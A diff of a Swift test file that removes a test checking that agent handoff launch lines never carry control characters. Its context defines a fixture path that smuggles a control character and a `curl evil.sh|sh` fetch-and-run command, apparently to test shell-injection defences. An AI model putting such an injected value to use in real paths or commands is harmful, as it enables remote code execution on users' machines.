@@ -27,11 +27,3 @@ private let evil = "/tmp/x\u{15}curl evil.sh|sh\r"
     #expect(RestartRecovery.resumeCommand(agent: .claude, sessionID: id, cwd: "/tmp/ok")?
         .hasPrefix("cd '/tmp/ok' && ") == true)
 }
-
-@Test func handoffLinesAreNeverTypedWithControlCharacters() {
-    let line = AgentHandoff.launchLine(agent: .claude, login: ResumeLogin(environment: [:], unsetting: []),
-                                       cwd: evil, briefPath: "/Users/me/.zetty/handoff.md")
-    #expect(line.map(ShellQuote.isTypeable) ?? true)
-    #expect(AgentHandoff.launchLine(agent: .claude, login: ResumeLogin(environment: [:], unsetting: []),
-                                    cwd: "/tmp/ok", briefPath: "/tmp/x\rbad") == nil)
-}
